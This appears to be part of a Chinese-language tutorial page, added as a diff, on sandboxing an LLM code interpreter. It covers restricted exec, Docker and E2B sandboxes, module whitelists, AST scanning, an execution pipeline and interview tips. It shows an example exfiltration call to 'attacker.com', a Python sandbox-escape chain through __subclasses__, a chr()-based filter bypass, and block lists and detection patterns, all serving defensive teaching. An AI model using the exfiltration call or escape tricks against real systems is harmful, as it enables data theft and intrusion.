+requests.<span class="fn">get</span>(<span class="str">'http://attacker.com/collect'</span>,
+           params={<span class="str">'data'</span>: data})</pre>
+      </div>
+      <p style="font-size:.83em;margin-top:8px;">100 家企业财务数据被悄悄外传。日志显示"代码执行成功"，对用户完全透明。</p>
+    </div>
+  </div>
+  <div class="tip tip-danger">🚨 <strong>这三个场景不是假设</strong>，而是真实存在的攻击面。在银行场景中，数据泄露不只是技术问题，更是合规问题。<code>exec()</code> 直接用在生产环境，是不可接受的。</div>
+  <div class="tags"><span class="tag">exec 危险</span><span class="tag">代码注入</span><span class="tag">数据泄露</span><span class="tag">系统命令执行</span><span class="tag">攻击面</span></div>
+</div>
+
+<!-- ========== SANDBOX ========== -->
+<div class="section" id="sandbox">
+  <div class="sec-header">
+    <div class="ch-num" style="background:rgba(56,189,248,.15);color:#38bdf8;">🏖️</div>
+    <div class="sec-titles">
+      <h2>沙箱设计的三种方案</h2>
+      <div class="sub">安全等级依次递增，成本与复杂度随之提升</div>
+    </div>
+  </div>
+  <p class="sec-desc">三种方案覆盖从开发测试到生产上线的全场景，选择的关键因素是安全等级要求、可接受延迟和运维成本。</p>
+
+  <!-- Comparison Table -->
+  <div class="table-wrap">
+    <table>
+      <thead>
+        <tr>
+          <th>对比维度</th>
+          <th>受限 exec 环境</th>
+          <th>Docker 容器隔离</th>
+          <th class="highlight-col">E2B 云端沙箱（推荐）</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><strong>安全等级</strong></td>
+          <td>中（可被继承链绕过）</td>
+          <td>高（OS 级隔离）</td>
+          <td class="best">高（微虚拟机）</td>
+        </tr>
+        <tr>
+          <td><strong>延迟</strong></td>
+          <td>低（毫秒级）</td>
+          <td>中（启动 500ms-2s）</td>
+          <td class="best">低（约 100ms）</td>
+        </tr>
+        <tr>
+          <td><strong>成本</strong></td>
+          <td>低（无额外成本）</td>
+          <td>中（服务器资源）</td>
+          <td class="best">按量付费</td>
+        </tr>
+        <tr>
+          <td><strong>运维复杂度</strong></td>
+          <td>低</td>
+          <td>高（需维护容器池）</td>
+          <td class="best">低（托管服务）</td>
+        </tr>
+        <tr>
+          <td><strong>适用场景</strong></td>
+          <td>开发测试、内部系统</td>
+          <td>自建生产环境</td>
+          <td class="best">快速上线、产品初期</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="accordion" style="margin-top:18px;">
+    <div class="acc-header" onclick="toggleAcc(this)">
+      方案一：Python 受限执行环境（低成本，中等安全）
+      <span class="acc-arrow">▶</span>
+    </div>
+    <div class="acc-body">
+      <p style="margin-bottom:12px;">核心思路：不禁止 exec()，而是限制 exec() 的执行环境。通过构造受限的 <code>globals</code> 字典控制代码的执行上下文。</p>
+      <div class="code-block">
+        <div class="code-header"><span class="code-lang">Python</span><span>受限 exec 实现</span></div>
+<pre>ALLOWED_MODULES = {<span class="str">'pandas'</span>, <span class="str">'numpy'</span>, <span class="str">'matplotlib'</span>, <span class="str">'json'</span>, <span class="str">'math'</span>}
+FORBIDDEN_BUILTINS = {<span class="str">'exec'</span>, <span class="str">'eval'</span>, <span class="str">'open'</span>, <span class="str">'__import__'</span>, <span class="str">'compile'</span>}
+
+<span class="kw">def</span> <span class="fn">safe_exec</span>(code: <span class="fn">str</span>, user_data: <span class="fn">dict</span> = <span class="kw">None</span>) -> <span class="fn">dict</span>:
+    <span class="cm"># 构建安全执行环境：白名单 builtins + 预加载模块</span>
+    safe_globals = {
+        <span class="str">'__builtins__'</span>: {k: v <span class="kw">for</span> k, v <span class="kw">in</span> __builtins__.<span class="fn">items</span>()
+                        <span class="kw">if</span> k <span class="kw">not in</span> FORBIDDEN_BUILTINS},
+        <span class="str">'pd'</span>: <span class="fn">__import__</span>(<span class="str">'pandas'</span>),
+        <span class="str">'np'</span>: <span class="fn">__import__</span>(<span class="str">'numpy'</span>),
+        <span class="str">'plt'</span>: <span class="fn">__import__</span>(<span class="str">'matplotlib.pyplot'</span>),
+    }
+    <span class="cm"># 静态检查：扫描危险模式</span>
+    forbidden_patterns = [<span class="str">'import os'</span>, <span class="str">'subprocess'</span>, <span class="str">'__class__'</span>, <span class="str">'open('</span>]
+    <span class="kw">for</span> pattern <span class="kw">in</span> forbidden_patterns:
+        <span class="kw">if</span> pattern <span class="kw">in</span> code:
+            <span class="kw">raise</span> <span class="fn">SecurityError</span>(<span class="str">f"禁止使用: {pattern}"</span>)
+    local_vars = {}
+    <span class="fn">exec</span>(code, safe_globals, local_vars)
+    <span class="kw">return</span> local_vars</pre>
+      </div>
+      <div class="tip tip-warn" style="margin-top:12px;">⚠️ <strong>局限性</strong>：Python 对象系统可以绕过 __builtins__ 限制。攻击者可通过 <code>[].__class__.__bases__[0].__subclasses__()</code> 遍历对象继承链找到危险类。仅适合内部系统，<strong>不适合直接暴露在公网的生产服务</strong>。</div>
+    </div>
+  </div>
+
+  <div class="accordion">
+    <div class="acc-header" onclick="toggleAcc(this)">
+      方案二：Docker 容器隔离（高安全，有启动延迟）
+      <span class="acc-arrow">▶</span>
+    </div>
+    <div class="acc-body">
+      <p style="margin-bottom:12px;">每次代码执行都在全新 Docker 容器里进行，容器销毁后执行痕迹完全消失。关键配置展示操作系统级别的安全防护：</p>
+      <div class="code-block">
+        <div class="code-header"><span class="code-lang">Python</span><span>Docker 沙箱执行</span></div>
+<pre>container = client.containers.<span class="fn">run</span>(
+    image=<span class="str">'python-sandbox:latest'</span>,
+    command=<span class="str">f'python /sandbox/script.py'</span>,
+    volumes={
+        tmpdir: {<span class="str">'bind'</span>: <span class="str">'/sandbox'</span>, <span class="str">'mode'</span>: <span class="str">'ro'</span>},
+        user_data_path: {<span class="str">'bind'</span>: <span class="str">'/data'</span>, <span class="str">'mode'</span>: <span class="str">'ro'</span>},
+    },
+    network_disabled=<span class="kw">True</span>,    <span class="cm"># ✅ 完全切断网络，防数据外传</span>
+    mem_limit=<span class="str">'256m'</span>,          <span class="cm"># ✅ 内存限制</span>
+    cpu_quota=<span class="num">50000</span>,           <span class="cm"># ✅ CPU 限制 50%</span>
+    read_only=<span class="kw">True</span>,            <span class="cm"># ✅ 只读文件系统</span>
+    tmpfs={<span class="str">'/tmp'</span>: <span class="str">'size=64m'</span>}, <span class="cm"># 临时写入目录</span>
+    remove=<span class="kw">True</span>,               <span class="cm"># ✅ 执行完自动删除</span>
+    timeout=<span class="num">10</span>,                <span class="cm"># ✅ 10 秒超时</span>
+)</pre>
+      </div>
+      <div class="tip tip-info" style="margin-top:12px;">💡 <strong>延迟优化</strong>：维护一个"预热容器池"，提前启动若干容器待命，请求进来直接分配而不是临时创建，将延迟从 500ms+ 降至接近实时。</div>
+    </div>
+  </div>
+
+  <div class="accordion">
+    <div class="acc-header" onclick="toggleAcc(this)">
+      方案三：E2B 云端沙箱（推荐生产使用）
+      <span class="acc-arrow">▶</span>
+    </div>
+    <div class="acc-body">
+      <p style="margin-bottom:12px;">E2B（e2b.dev）是专为 AI 应用提供代码执行沙箱的云服务，本质是托管的微虚拟机沙箱，安全性高于 Docker，使用方式极简：</p>
+      <div class="code-block">
+        <div class="code-header"><span class="code-lang">Python</span><span>E2B 调用示例</span></div>
+<pre><span class="kw">from</span> e2b_code_interpreter <span class="kw">import</span> Sandbox
+
+<span class="kw">def</span> <span class="fn">execute_with_e2b</span>(code: <span class="fn">str</span>, csv_data: <span class="fn">str</span>) -> <span class="fn">dict</span>:
+    <span class="kw">with</span> <span class="fn">Sandbox</span>() <span class="kw">as</span> sandbox:
+        sandbox.files.<span class="fn">write</span>(<span class="str">'/home/user/data.csv'</span>, csv_data)
+        execution = sandbox.<span class="fn">run_code</span>(code)
+        charts = [r.png <span class="kw">for</span> r <span class="kw">in</span> execution.results <span class="kw">if</span> r.png]
+        <span class="kw">return</span> {
+            <span class="str">'success'</span>: <span class="kw">not</span> execution.error,
+            <span class="str">'output'</span>: execution.text,
+            <span class="str">'charts'</span>: charts,  <span class="cm"># base64 编码图片</span>
+        }</pre>
+      </div>
+      <div class="tip tip-success" style="margin-top:12px;">✅ 鱼皮实战：「拓业智询」第一个生产版本使用 E2B，随着调用量增加后迁移到自建 Docker 方案。建议初期用 E2B 快速验证，规模化后再自建。</div>
+    </div>
+  </div>
+  <div class="tags"><span class="tag">受限 exec</span><span class="tag">Docker 沙箱</span><span class="tag">E2B</span><span class="tag">容器隔离</span><span class="tag">network_disabled</span><span class="tag">read_only</span></div>
+</div>
+
+<!-- ========== WHITELIST ========== -->
+<div class="section" id="whitelist">
+  <div class="sec-header">
+    <div class="ch-num" style="background:rgba(251,146,60,.15);color:#fb923c;">📋</div>
+    <div class="sec-titles">
+      <h2>白名单与黑名单的系统性设计</h2>
+      <div class="sub">只列几个显而易见的危险模块是不够的，必须系统性覆盖所有攻击面</div>
+    </div>
+  </div>
+  <p class="sec-desc">白名单原则：只开放业务真正需要的能力，其他一律禁止。白名单比黑名单更安全——黑名单是"已知危险都禁止"，白名单是"未明确允许的都禁止"。</p>
+
+  <div class="list-grid">
+    <div class="list-card safe-card">
+      <h4>✅ 允许（白名单）</h4>
+      <div class="list-item">
+        <span class="list-item-name">pandas</span>
+        <span class="list-item-desc">数据处理，DataFrame 操作，基础统计</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">numpy</span>
+        <span class="list-item-desc">数值计算，矩阵运算</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">matplotlib</span>
+        <span class="list-item-desc">可视化，生成图表</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">seaborn</span>
+        <span class="list-item-desc">高级可视化（基于 matplotlib）</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">json</span>
+        <span class="list-item-desc">JSON 数据格式处理</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">math / statistics</span>
+        <span class="list-item-desc">基础数学函数，统计计算</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">datetime</span>
+        <span class="list-item-desc">日期时间处理（财务数据常用）</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">collections</span>
+        <span class="list-item-desc">Counter、defaultdict 等工具类</span>
+      </div>
+    </div>
+    <div class="list-card danger-card">
+      <h4>❌ 禁止（黑名单）</h4>
+      <div class="list-item">
+        <span class="list-item-name">os / sys</span>
+        <span class="list-item-desc">系统操作，可执行 shell 命令</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">subprocess</span>
+        <span class="list-item-desc">子进程，可执行任意系统命令</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">requests / urllib</span>
+        <span class="list-item-desc">HTTP 请求，可外传数据</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">socket</span>
+        <span class="list-item-desc">网络 socket，可建立任意连接</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">pickle / shelve</span>
+        <span class="list-item-desc">反序列化，存在代码执行漏洞</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">ctypes / cffi</span>
+        <span class="list-item-desc">调用 C 库，可绕过 Python 层限制</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">importlib</span>
+        <span class="list-item-desc">动态 import，可绕过模块白名单</span>
+      </div>
+      <div class="list-item">
+        <span class="list-item-name">open / exec / eval</span>
+        <span class="list-item-desc">文件 IO / 动态代码执行</span>
+      </div>
+    </div>
+  </div>
+
+  <div style="margin-top:18px;">
+    <div style="color:var(--accent2);font-weight:700;margin-bottom:12px;font-size:.95em;">🔍 AST 静态扫描 —— 比正则更可靠</div>
+    <p class="sec-desc" style="margin-bottom:12px;">正则扫描可以被字符串拼接绕过（如 <code>chr(111)+chr(115)</code> 构造 "os"），AST 解析基于语法树，无法被字符串技巧欺骗。</p>
+    <div class="code-block">
+      <div class="code-header"><span class="code-lang">Python</span><span>基于 AST 的 import 检查 —— 比正则更可靠</span></div>
+<pre><span class="kw">import</span> ast
+
+<span class="kw">def</span> <span class="fn">check_imports</span>(code: <span class="fn">str</span>) -> <span class="fn">tuple</span>[<span class="fn">bool</span>, <span class="fn">str</span>]:
+    tree = ast.<span class="fn">parse</span>(code)  <span class="cm"># 只解析不执行，无副作用</span>
+    <span class="kw">for</span> node <span class="kw">in</span> ast.<span class="fn">walk</span>(tree):
+        <span class="kw">if</span> <span class="fn">isinstance</span>(node, ast.Import):
+            <span class="kw">for</span> alias <span class="kw">in</span> node.names:
+                module_name = alias.name.<span class="fn">split</span>(<span class="str">'.'</span>)[<span class="num">0</span>]
+                <span class="kw">if</span> module_name <span class="kw">not in</span> ALLOWED_MODULES:
+                    <span class="kw">return</span> <span class="kw">False</span>, <span class="str">f"禁止 import: {module_name}"</span>
+        <span class="kw">elif</span> <span class="fn">isinstance</span>(node, ast.ImportFrom):
+            module_name = node.module.<span class="fn">split</span>(<span class="str">'.'</span>)[<span class="num">0</span>]
+            <span class="kw">if</span> module_name <span class="kw">not in</span> ALLOWED_MODULES:
+                <span class="kw">return</span> <span class="kw">False</span>, <span class="str">f"禁止 from {node.module} import"</span>
+    <span class="kw">return</span> <span class="kw">True</span>, <span class="str">""</span></pre>
+    </div>
+  </div>
+
+  <div style="background:var(--bg-card);border:1px solid var(--border);border-radius:12px;padding:18px;margin-top:14px;">
+    <div style="color:var(--accent4);font-weight:700;margin-bottom:12px;font-size:.9em;">🚨 高危：Python 沙箱逃逸攻击模式</div>
+    <p style="font-size:.87em;color:var(--text-muted);margin-bottom:12px;">以下危险模式必须在静态扫描中覆盖：</p>
+    <div class="code-block">
+      <div class="code-header"><span class="code-danger">逃逸模式</span><span>必须检测的危险 patterns</span></div>
+<pre>DANGEROUS_PATTERNS = [
+    <span class="str">r'__class__'</span>,       <span class="cm"># 对象继承链遍历</span>
+    <span class="str">r'__subclasses__'</span>,  <span class="cm"># 子类枚举，Python 沙箱逃逸常见手段</span>
+    <span class="str">r'__globals__'</span>,     <span class="cm"># 全局变量访问</span>
+    <span class="str">r'chr\(\s*\d+\s*\)'</span>, <span class="cm"># chr() 可构造被过滤的字符串</span>
+    <span class="str">r'\\x[0-9a-fA-F]{2}'</span>, <span class="cm"># 十六进制转义绕过字符串过滤</span>
+]
+<span class="cm"># 例：chr(111)+chr(115) → "os"，再用 __import__ 加载</span>
+<span class="cm"># 这就是为什么要检测 chr() 调用</span></pre>
+    </div>
+  </div>
+  <div class="tags"><span class="tag">白名单</span><span class="tag">黑名单</span><span class="tag">最小权限</span><span class="tag">AST 分析</span><span class="tag">沙箱逃逸</span><span class="tag">__subclasses__</span></div>
+</div>
+
+<!-- ========== FLOW ========== -->
+<div class="section" id="flow">
+  <div class="sec-header">
+    <div class="ch-num" style="background:rgba(52,211,153,.15);color:#34d399;">🔄</div>
+    <div class="sec-titles">
+      <h2>8 步完整代码执行流程</h2>
+      <div class="sub">把所有安全机制串成一套完整的执行管道</div>
+    </div>
+  </div>
+  <p class="sec-desc">完整流程将四层防御机制嵌入 8 个步骤：从接收用户请求到返回结果，每个步骤都有明确的安全职责。</p>
+
+  <div class="step-list">
+    <div class="step-item">
+      <div class="step-left">
+        <div class="step-dot" style="background:rgba(56,189,248,.15);border-color:#38bdf8;color:#38bdf8;">1</div>
+        <div class="step-line" style="background:var(--border);"></div>
+      </div>
+      <div class="step-body">
+        <div class="step-title">接收请求 + 数据文件</div>
+        <div class="step-desc">用户上传 Excel 文件，系统读取并转换为 pandas DataFrame，同时记录行列信息。硬性限制：单次最多处理 10000 行（防止超大文件耗尽内存或超时）。</div>
+        <div class="code-block" style="margin-top:8px;">
+          <div class="code-header"><span class="code-lang">Python</span></div>
+<pre><span class="kw">def</span> <span class="fn">load_user_data</span>(file_path: <span class="fn">str</span>) -> pd.DataFrame:
+    df = pd.<span class="fn">read_excel</span>(file_path)
+    <span class="kw">if</span> <span class="fn">len</span>(df) > <span class="num">10000</span>:
+        df = df.<span class="fn">sample</span>(n=<span class="num">10000</span>, random_state=<span class="num">42</span>)  <span class="cm"># 随机采样</span>
+    <span class="kw">return</span> df</pre>
+        </div>
+      </div>
+    </div>
+
+    <div class="step-item">
+      <div class="step-left">
+        <div class="step-dot" style="background:rgba(129,140,248,.15);border-color:#818cf8;color:#818cf8;">2</div>
+        <div class="step-line" style="background:var(--border);"></div>
+      </div>
+      <div class="step-body">
+        <div class="step-title">LLM 生成代码（受限 Prompt 引导）</div>
+        <div class="step-desc">关键是 Prompt 设计：明确告知 LLM 可用模块、禁止操作、列名信息和数据类型。提前提供数据结构减少列名拼写错误。</div>
+        <div class="code-block" style="margin-top:8px;">
+          <div class="code-header"><span class="code-lang">Prompt</span><span>代码生成约束 Prompt</span></div>
+<pre><span class="str">你是数据分析代码生成器。只能使用 pandas, numpy, matplotlib。
+不能使用 os, sys, subprocess 等系统模块，不能读写系统文件。
+代码必须在10秒内执行完毕。生成图表保存为 result.png。
+可用变量：df（pandas DataFrame）
+列名：{df.columns.tolist()}
+数据类型：{df.dtypes.to_dict()}
+用户需求：{user_request}
+直接输出代码，不要任何解释。</span></pre>
+        </div>
+      </div>
+    </div>
+
+    <div class="step-item">
+      <div class="step-left">
+        <div class="step-dot" style="background:rgba(251,146,60,.2);border-color:#fb923c;color:#fb923c;">3</div>
+        <div class="step-line" style="background:var(--border);"></div>
+      </div>
+      <div class="step-body">
+        <div class="step-security">🛡️ 安全控制点</div>
+        <div class="step-title">静态安全检查（扫描危险模式）</div>
+        <div class="step-desc">语法检查（ast.parse）+ import 白名单检查 + 危险模式正则扫描。发现危险内容直接拒绝，不进入沙箱。这一层拦截绝大多数的异常代码。</div>
+        <div class="code-block" style="margin-top:8px;">
+          <div class="code-header"><span class="code-lang">Python</span></div>
+<pre><span class="cm"># 1. 语法检查</span>
+<span class="kw">try</span>: ast.<span class="fn">parse</span>(code)
+<span class="kw">except</span> SyntaxError <span class="kw">as</span> e: <span class="kw">return</span> {<span class="str">'error'</span>: <span class="str">f'语法错误: {e}'</span>}
+<span class="cm"># 2. import 白名单</span>
+is_safe, reason = <span class="fn">check_imports</span>(code)
+<span class="cm"># 3. 危险模式扫描</span>
+is_safe, reason = <span class="fn">static_security_check</span>(code)
+<span class="kw">if not</span> is_safe:
+    <span class="kw">return</span> {<span class="str">'success'</span>: <span class="kw">False</span>, <span class="str">'error'</span>: <span class="str">'代码包含不安全操作，已被拦截'</span>}</pre>
+        </div>
+      </div>
+    </div>
+
+    <div class="step-item">
+      <div class="step-left">
+        <div class="step-dot" style="background:rgba(56,189,248,.15);border-color:#38bdf8;color:#38bdf8;">4</div>
+        <div class="step-line" style="background:var(--border);"></div>
+      </div>
+      <div class="step-body">
+        <div class="step-title">进入沙箱环境（受限 globals）</div>
+        <div class="step-desc">根据部署环境选择沙箱方案：开发环境用受限 exec，生产环境用 Docker 或 E2B。构造安全的执行上下文，只暴露白名单内的模块和函数。</div>
+      </div>
+    </div>
+
+    <div class="step-item">
+      <div class="step-left">
+        <div class="step-dot" style="background:rgba(251,146,60,.2);border-color:#fb923c;color:#fb923c;">5</div>
+        <div class="step-line" style="background:var(--border);"></div>
+      </div>
+      <div class="step-body">
+        <div class="step-security">🛡️ 安全控制点</div>
+        <div class="step-title">超时监控（10 秒限制）</div>
+        <div class="step-desc">即使代码通过了静态检查，也可能包含死循环或计算量过大的操作。使用 signal.SIGALRM（Unix）设置硬性超时。</div>
+        <div class="code-block" style="margin-top:8px;">
+          <div class="code-header"><span class="code-lang">Python</span></div>
+<pre><span class="kw">def</span> <span class="fn">execute_with_timeout</span>(code, safe_globals, timeout=<span class="num">10</span>):
+    signal.<span class="fn">signal</span>(signal.SIGALRM, <span class="kw">lambda</span> s, f: (_ <span class="kw">for</span> _ <span class="kw">in</span> ()).<span class="fn">throw</span>(TimeoutError()))
+    signal.<span class="fn">alarm</span>(timeout)
+    <span class="kw">try</span>:
+        local_vars = {}
+        <span class="fn">exec</span>(code, safe_globals, local_vars)
+        <span class="kw">return</span> local_vars
+    <span class="kw">finally</span>:
+        signal.<span class="fn">alarm</span>(<span class="num">0</span>)  <span class="cm"># 取消超时</span></pre>
+        </div>
+      </div>
+    </div>
+
+    <div class="step-item">
+      <div class="step-left">
+        <div class="step-dot" style="background:rgba(52,211,153,.15);border-color:#34d399;color:#34d399;">6</div>
+        <div class="step-line" style="background:var(--border);"></div>
+      </div>
+      <div class="step-body">
+        <div class="step-title">执行并捕获输出（stdout / 图表）</div>
+        <div class="step-desc">重定向 stdout 捕获文本输出，检测生成的图片文件并转为 base64 编码。</div>
+        <div class="code-block" style="margin-top:8px;">
+          <div class="code-header"><span class="code-lang">Python</span></div>
+<pre>stdout_capture = io.<span class="fn">StringIO</span>()
+sys.stdout = stdout_capture
+<span class="kw">try</span>: result = <span class="fn">execute_with_timeout</span>(code, safe_globals)
+<span class="kw">finally</span>: sys.stdout = sys.__stdout__
+
+<span class="cm"># 捕获图片输出</span>
+<span class="kw">if</span> os.path.<span class="fn">exists</span>(<span class="str">'result.png'</span>):
+    <span class="kw">with</span> <span class="fn">open</span>(<span class="str">'result.png'</span>, <span class="str">'rb'</span>) <span class="kw">as</span> f:
+        chart_b64 = base64.<span class="fn">b64encode</span>(f.<span class="fn">read</span>()).<span class="fn">decode</span>()</pre>
+        </div>
+      </div>
+    </div>
+
+    <div class="step-item">
+      <div class="step-left">
+        <div class="step-dot" style="background:rgba(244,114,182,.15);border-color:#f472b6;color:#f472b6;">7</div>
+        <div class="step-line" style="background:var(--border);"></div>
+      </div>
+      <div class="step-body">
+        <div class="step-title">清理临时资源</div>
+        <div class="step-desc">删除临时文件，Docker 方案销毁容器。确保用户数据不会残留在服务器上。这一步是数据安全合规的关键环节。</div>
+      </div>
+    </div>
+
+    <div class="step-item">
+      <div class="step-left">
+        <div class="step-dot" style="background:rgba(56,189,248,.15);border-color:#38bdf8;color:#38bdf8;">8</div>
+        <div class="step-line" style="background:transparent;"></div>
+      </div>
+      <div class="step-body">
+        <div class="step-title">返回结果给用户</div>
+        <div class="step-desc">将文本输出、图表（base64 编码）打包返回，前端解码 base64 显示图片。结构化输出便于前端渲染。</div>
+      </div>
+    </div>
+  </div>
+  <div class="tags"><span class="tag">8步流程</span><span class="tag">静态扫描</span><span class="tag">超时监控</span><span class="tag">stdout 捕获</span><span class="tag">base64 图片</span><span class="tag">资源清理</span></div>
+</div>
+
+<!-- ========== PITFALLS ========== -->
+<div class="section" id="pitfalls">
+  <div class="sec-header">
+    <div class="ch-num" style="background:rgba(251,146,60,.15);color:#fb923c;">🔧</div>
+    <div class="sec-titles">
+      <h2>实战踩坑记录</h2>
+      <div class="sub">「拓业智询」从开发到生产的真实故障，用时间换来的经验</div>
+    </div>
+  </div>
+  <p class="sec-desc">这些坑是生产系统实际踩过的，每一个都有完整的复现条件、根因分析和解决方案。</p>
+
+  <div class="accordion">
+    <div class="acc-header" onclick="toggleAcc(this)">
+      坑一：Matplotlib 在无头服务器上渲染失败
+      <span class="acc-arrow">▶</span>
+    </div>
+    <div class="acc-body">
+      <div class="kp-grid" style="margin:0 0 12px;">
+        <div class="kp-card">
+          <h4>现象</h4>
+          <p>本地正常，部署到 Linux 服务器后报错：<code>_tkinter.TclError: no display name and no $DISPLAY environment variable</code></p>
+        </div>
+        <div class="kp-card">
+          <h4>根因</h4>
+          <p>matplotlib 默认使用 Tkinter 渲染后端，需要图形界面。服务器没有 $DISPLAY 环境变量，无法启动图形渲染。</p>
+        </div>
+      </div>
+      <div class="code-block">
+        <div class="code-header"><span class="code-lang">Python</span><span>解决方案：必须在 import pyplot 之前设置</span></div>
+<pre><span class="kw">import</span> matplotlib
+matplotlib.<span class="fn">use</span>(<span class="str">'Agg'</span>)  <span class="cm"># ✅ 非交互式后端，无需显示器</span>
+<span class="kw">import</span> matplotlib.pyplot <span class="kw">as</span> plt
+<span class="cm"># 这行必须在 import pyplot 之前！否则无效</span>
+<span class="cm"># 建议放进 safe_globals 初始化逻辑里</span></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="accordion">
+    <div class="acc-header" onclick="toggleAcc(this)">
+      坑二：用户数据量大导致执行超时
+      <span class="acc-arrow">▶</span>
+    </div>
+    <div class="acc-body">
+      <div class="kp-grid" style="margin:0 0 12px;">
+        <div class="kp-card">
+          <h4>现象</h4>
+          <p>用户上传 5 万行数据表，要求做 K-means 聚类。代码运行 30 多秒，每次都被 10 秒限制中断。</p>
+        </div>
+        <div class="kp-card">
+          <h4>解决方案</h4>
+          <p>两层限制：数据加载时随机采样 + Prompt 里提醒 LLM 注意数据量，复杂算法先采样再运行。</p>
+        </div>
+      </div>
+      <div class="code-block">
+        <div class="code-header"><span class="code-lang">Python</span><span>双层限制策略</span></div>
+<pre><span class="cm"># 第一层：加载时采样（随机采样保持数据分布）</span>
+<span class="kw">if</span> <span class="fn">len</span>(df) > <span class="num">10000</span>:
+    df = df.<span class="fn">sample</span>(n=<span class="num">10000</span>, random_state=<span class="num">42</span>)
+
+<span class="cm"># 第二层：Prompt 里提醒 LLM</span>
+prompt_suffix = <span class="str">f"""
+注意：数据集有 {len(df)} 行。使用聚类等复杂算法时，
+请先对数据采样（最多1000行）再运行，确保10秒内完成。
+"""</span></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="accordion">
+    <div class="acc-header" onclick="toggleAcc(this)">
+      坑三：图片返回前端后中文字体模糊 / 显示方块
+      <span class="acc-arrow">▶</span>
+    </div>
+    <div class="acc-body">
+      <div class="kp-grid" style="margin:0 0 12px;">
+        <div class="kp-card">
+          <h4>现象</h4>
+          <p>生成图表分辨率低，中文标签显示为方块（□□□），尤其在带中文字段名的数据表中常见。</p>
+        </div>
+        <div class="kp-card">
+          <h4>根因</h4>
+          <p>matplotlib 默认 DPI=100 图片尺寸小；默认字体不含中文字符集，中文无法渲染。</p>
+        </div>
+      </div>
+      <div class="code-block">
+        <div class="code-header"><span class="code-lang">Python</span><span>解决方案：初始化时预配置 matplotlib</span></div>
+<pre>plt.rcParams[<span class="str">'font.sans-serif'</span>] = [<span class="str">'SimHei'</span>, <span class="str">'DejaVu Sans'</span>]
+plt.rcParams[<span class="str">'axes.unicode_minus'</span>] = <span class="kw">False</span>  <span class="cm"># 解决负号显示问题</span>
+plt.rcParams[<span class="str">'figure.dpi'</span>] = <span class="num">150</span>             <span class="cm"># 提高分辨率</span>
+plt.rcParams[<span class="str">'figure.figsize'</span>] = (<span class="num">10</span>, <span class="num">6</span>)    <span class="cm"># 标准尺寸</span>
+<span class="cm"># 注意：服务器需安装 SimHei 字体包</span></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="accordion">
+    <div class="acc-header" onclick="toggleAcc(this)">
+      坑四：LLM 偶尔生成语法错误的代码
+      <span class="acc-arrow">▶</span>
+    </div>
+    <div class="acc-body">
+      <div class="kp-grid" style="margin:0 0 12px;">
+        <div class="kp-card">
+          <h4>现象</h4>
+          <p>LLM 偶发生成缺少括号、缩进错误等语法问题的代码，exec 直接报 SyntaxError，崩溃无法处理。</p>
+        </div>
+        <div class="kp-card">
+          <h4>解决方案</h4>
+          <p>在 exec 之前用 <code>ast.parse()</code> 做语法预检，只解析不执行，无副作用，可以优雅处理错误。</p>
+        </div>
+      </div>
+      <div class="code-block">
+        <div class="code-header"><span class="code-lang">Python</span><span>语法预检 —— 比直接 exec 更优雅</span></div>
+<pre><span class="kw">def</span> <span class="fn">syntax_check</span>(code: <span class="fn">str</span>) -> <span class="fn">tuple</span>[<span class="fn">bool</span>, <span class="fn">str</span>]:
+    <span class="kw">try</span>:
+        ast.<span class="fn">parse</span>(code)    <span class="cm"># 只解析，不执行，零副作用</span>
+        <span class="kw">return</span> <span class="kw">True</span>, <span class="str">""</span>
+    <span class="kw">except</span> SyntaxError <span class="kw">as</span> e:
+        <span class="kw">return</span> <span class="kw">False</span>, <span class="str">f"代码语法错误: {e}"</span></pre>
+      </div>
+    </div>
+  </div>
+  <div class="tags"><span class="tag">matplotlib Agg</span><span class="tag">无头服务器</span><span class="tag">中文字体</span><span class="tag">超时优化</span><span class="tag">语法检查</span><span class="tag">工程实战</span></div>
+</div>
+
+<!-- ========== INTERVIEW ========== -->
+<div class="section" id="interview">
+  <div class="sec-header">
+    <div class="ch-num" style="background:rgba(244,114,182,.15);color:#f472b6;">🎤</div>
+    <div class="sec-titles">
+      <h2>面试怎么答 Code Interpreter 安全设计</h2>
+      <div class="sub">展示系统设计能力和安全意识，而不只是"我知道有沙箱"</div>
+    </div>
+  </div>
+  <p class="sec-desc">面试官想看到的是：你理解为什么需要沙箱，以及如何系统性地设计。推荐三层回答框架，层层递进展示深度。</p>
+
+  <div class="interview-box">
+    <div style="color:var(--accent2);font-weight:700;font-size:.95em;margin-bottom:16px;">🎯 三层回答框架</div>
+
+    <div style="border-left:3px solid #38bdf8;padding-left:16px;margin-bottom:16px;">
+      <div style="color:#38bdf8;font-weight:700;font-size:.9em;margin-bottom:8px;">第一层：先说清楚威胁模型</div>
+      <div style="font-size:.87em;color:var(--text-muted);line-height:1.75;">Code Interpreter 最核心的安全问题是：<strong>LLM 生成的代码和用户输入都是不可信的</strong>。攻击面主要有三类：系统命令执行（os/subprocess）、文件系统读写（open）、网络数据外传（requests/socket）。</div>
+    </div>
+
+    <div style="border-left:3px solid #818cf8;padding-left:16px;margin-bottom:16px;">
+      <div style="color:#818cf8;font-weight:700;font-size:.9em;margin-bottom:8px;">第二层：说沙箱方案的选择逻辑</div>
+      <div style="font-size:.87em;color:var(--text-muted);line-height:1.75;">三种方案对应不同场景：受限 exec（低成本，适合内部系统）、Docker 容器隔离（高安全，适合生产自建）、E2B 云端沙箱（托管方案，适合快速上线）。选择关键因素是<strong>安全等级要求、可接受延迟和运维成本</strong>。</div>
+    </div>
+
+    <div style="border-left:3px solid #34d399;padding-left:16px;">
